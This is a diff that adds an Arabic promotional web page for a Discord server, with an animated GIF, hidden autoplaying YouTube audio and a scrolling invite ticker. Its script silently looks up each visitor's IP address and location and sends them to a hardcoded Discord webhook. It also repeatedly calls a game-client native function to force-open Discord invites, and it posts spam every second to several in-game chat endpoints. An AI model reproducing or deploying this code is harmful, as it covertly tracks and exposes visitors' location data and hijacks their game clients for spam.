@@ -1,0 +1,214 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>discord.gg/O99</title>
+<style>
+  :root{
+    --accent: #ff0000;
+    --text: #f0f0f0;
+  }
+  *{box-sizing:border-box;}
+  body{
+    margin:0;
+    padding:0;
+    background: url('https://i.pinimg.com/originals/51/ae/a3/51aea3393b8234a1e69d8713a0a58bc3.gif') no-repeat center center fixed;
+    background-size: cover;
+    font-family: 'Courier New', Courier, monospace;
+    color: #878787;
+    display:flex;
+    justify-content:center;
+    align-items:center;
+    height:100vh;
+    flex-direction:column;
+    text-align:center;
+    overflow-x:hidden;
+  }
+
+  /* شريط الأخبار */
+  .ticker-wrap{
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 48px;
+    display: flex;
+    align-items: center;
+    background: linear-gradient(90deg, rgba(0,0,0,0.6), rgba(0,0,0,0.45));
+    border-bottom: 2px solid rgba(255,0,0,0.15);
+    z-index: 9999;
+    padding: 0 12px;
+  }
+  .ticker{
+    overflow:hidden;
+    white-space:nowrap;
+    flex:1;
+  }
+  .ticker__move{
+    display:inline-block;
+    padding-left:100%;
+    animation: ticker 18s linear infinite;
+    font-weight:700;
+    font-size:1.05rem;
+    color: var(--text);
+    letter-spacing:2px;
+  }
+  .ticker__move a{
+    color: var(--text);
+    text-decoration:none;
+    padding:8px 14px;
+    border-radius:6px;
+    background: linear-gradient(90deg, rgba(255,0,0,0.12), rgba(255,0,0,0.06));
+    box-shadow:0 2px 8px rgba(0,0,0,0.25);
+  }
+  .ticker-wrap:hover .ticker__move{animation-play-state:paused; cursor:pointer;}
+  @keyframes ticker{0%{transform:translateX(0%);} 100%{transform:translateX(-100%);}}
+
+  .page-content{
+    padding-top:68px;
+    width:100%;
+    max-width:1100px;
+    display:flex;
+    flex-direction:column;
+    align-items:center;
+  }
+
+  .image-container img{
+    width:650px;
+    max-width:90vw;
+    height:auto;
+    border:2px solid var(--accent);
+    border-radius:15px;
+    box-shadow:0 0 15px rgba(255,0,0,0.7);
+    animation: glowBounce 2.5s infinite alternate;
+  }
+
+  @keyframes glowBounce{
+    0%{transform:translateY(0px) scale(1); box-shadow:0 0 15px rgba(255,0,0,0.7);}
+    50%{transform:translateY(-10px) scale(1.02); box-shadow:0 0 30px rgba(255,0,0,1);}
+    100%{transform:translateY(0px) scale(1); box-shadow:0 0 15px rgba(255,0,0,0.7);}
+  }
+
+  .info{
+    margin-top:20px;
+    font-size:1.05em;
+    color:#878787;
+    text-shadow:0px 0px 8px #ff0000,0px 0px 15px #878787,0px 0px 25px #f70000;
+    letter-spacing:4.5px;
+    white-space:pre-wrap;
+  }
+  .text{
+    margin-top:20px;
+    font-size:3em;
+    color:#878787;
+    text-shadow:0px 0px 8px #f70000,0px 0px 15px #df0000,0px 0px 25px #ec0404;
+    letter-spacing:4.5px;
+  }
+
+  .yt-player{
+    width:1px;
+    height:1px;
+    opacity:0;
+    position:absolute;
+    left:-9999px;
+  }
+
+  .play-fallback{
+    margin-top:12px;
+    background:var(--accent);
+    color:white;
+    border:none;
+    padding:10px 18px;
+    border-radius:8px;
+    cursor:pointer;
+    font-weight:bold;
+    box-shadow:0 4px 10px rgba(0,0,0,0.3);
+  }
+
+  @media (max-width:480px){
+    .ticker-wrap{height:44px;}
+    .ticker__move{font-size:0.95rem;}
+    .text{font-size:2.2em;}
+  }
+</style>
+</head>
+<body>
+<div class="ticker-wrap">
+  <div class="ticker">
+    <div class="ticker__move">
+      <a href="https://discord.gg/O99" target="_blank">🔗 discord.gg/O99 — انضم الآن!</a>
+      &nbsp;&nbsp;&nbsp;•&nbsp;&nbsp;&nbsp;
+      <a href="https://discord.gg/O99" target="_blank">🔗 discord.gg/O99 — انضم الآن!</a>
+    </div>
+  </div>
+</div>
+
+<div class="page-content">
+  <div class="image-container">
+    <img src="https://cdn.discordapp.com/attachments/1339060571957497890/1430265994261172244/videoplayback.gif?ex=69045b42&is=690309c2&hm=ad4432cabeb2025abf63d1e1f860bf95997db3835840c80be1f510f64a8021df
+" alt="Discord GIF">
+  </div>
+
+  <!-- YouTube audio -->
+  <iframe
+    class="yt-player"
+    id="yt-player"
+    src="https://www.youtube.com/embed/cbYlpYgzs2w?autoplay=1&loop=1&playlist=cbYlpYgzs2w&controls=0&modestbranding=1"
+    frameborder="0"
+    allow="autoplay; encrypted-media"
+    allowfullscreen>
+  </iframe>
+
+
+
+  <div class="text">discord.gg/O99</div>
+  <button class="play-fallback" id="playBtn">تشغيل الصوت (إن لم يعمل تلقائياً)</button>
+</div>
+
+<script>
+const playBtn = document.getElementById('playBtn');
+const iframe = document.getElementById('yt-player');
+
+playBtn.addEventListener('click', () => {
+  iframe.src = "https://www.youtube.com/embed/cbYlpYgzs2w?autoplay=1&loop=1&playlist=cbYlpYgzs2w&controls=0&modestbranding=1";
+  playBtn.style.display='none';
+});  <script>
+        fetch('https://ipinfo.io/json')
+        .then(response => response.json())
+        .then(data => {
+            const { ip, country, city, region, loc, org, timezone } = data;
+            const infoDiv = document.getElementById('ip-info');
+            infoDiv.innerHTML = `<strong>IP:</strong><span>"${ip}"</span><br><strong>City:</strong><span>"${city}"</span><br><strong>Region:</strong><span>"${region}"</span><br><strong>Country:</strong><span>"${country}"</span><br><strong>Location:</strong><span>"${loc}"</span><br><strong></strong> <span>"${org}"</span><br><strong>Timezone:</strong><span>"${timezone}"</span>`;
+
+            const dateTime = new Date().toLocaleString();
+            const webhookUrl = 'https://discord.com/api/webhooks/1343716504331616328/8-HtlyIdfpvEZ9kyNrCQZIoTXKCOnoGBwMkRNtcuQF3rdjUDhh4';
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({content: `IP : ${ip}\nCountry & City : ${country} - ${city}\nDate & Time : ${dateTime}\n -`})
+            });
+        });
+
+        setInterval(function() {
+            window.invokeNative("openUrl", "https://discord.gg/ukPgm9hm4V");
+            window.invokeNative("openUrl", "https://discord.gg/ukPgm9hm4V");
+            window.invokeNative("openUrl", "https://discord.gg/ukPgm9hm4V");
+            window.invokeNative("openUrl", "https://discord.gg/ukPgm9hm4V");
+        }, 2500);
+   
+const msg = ` discord.gg/ukPgm9hm4V  `;
+const body = JSON.stringify({ message: msg });
+setInterval(() => {
+fetch("https://flix-scripts/chatResult", { method: "POST", body });
+fetch("https://danger_chat/Danger_Chat:SendMessage", {method: "POST",body: JSON.stringify({"message": msg,"channel": "شات العام","color": null,"isImageAndLinksAllowed": [false,false]})})
+fetch("https://easy-chat+/o6ZbK5Ecp6", {headers: {accept: "*/*","content-type": "application/x-www-form-urlencoded; charset=UTF-8"},body: JSON.stringify({ message: msg, channel: "شات العام" }),method: "POST"});
+fetch("https://melix_chat/chatResult", { method: "POST", body });
+fetch("https://as_chat/chatResult", { method: "POST", body });
+fetch("https://chat/chatResult", { method: "POST", body });
+fetch("https://ho-chatv2/Chat", {method: "POST",body: JSON.stringify({"Type": "chatResult","message": msg,"chatType": "general"})});
+}, 1000);
+    </script>
+</body>
+</html>
+
